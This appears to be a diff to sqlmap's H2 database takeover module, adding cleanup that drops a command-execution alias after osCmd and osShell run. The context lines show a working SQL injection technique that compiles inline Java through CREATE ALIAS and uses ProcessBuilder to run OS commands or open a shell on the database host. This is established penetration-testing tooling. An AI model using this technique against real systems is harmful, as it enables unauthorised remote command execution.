@@ -17,11 +17,19 @@ from plugins.generic.takeover import Takeover as GenericTakeover
 class Takeover(GenericTakeover):
     def osCmd(self):
         self._createExecAlias()
-        self.runCmd(conf.osCmd)
+
+        try:
+            self.runCmd(conf.osCmd)
+        finally:
+            self._dropExecAlias()
 
     def osShell(self):
         self._createExecAlias()
-        self.shell()
+
+        try:
+            self.shell()
+        finally:
+            self._dropExecAlias()
 
     def _createExecAlias(self):
         # NOTE: H2 compiles an inline Java source alias that shells out; the $$-delimited body avoids
@@ -33,6 +41,11 @@ class Takeover(GenericTakeover):
             # statement keyword that sqlmap's cleanQuery() would upper-case and break the case-sensitive Java
             source = 'String x(String c) throws Exception { return new String(new ProcessBuilder(new String[]{%s,c}).start().getInputStream().readAllBytes()); }' % argv
             inject.goStacked("CREATE ALIAS IF NOT EXISTS %s AS $$ %s $$" % (kb.h2ExecAlias, source))
+
+    def _dropExecAlias(self):
+        if kb.get("h2ExecAlias"):
+            inject.goStacked("DROP ALIAS IF EXISTS %s" % kb.h2ExecAlias, silent=True)
+            kb.h2ExecAlias = None
 
     def h2ExecCmd(self, cmd, silent=False):
         self._createExecAlias()
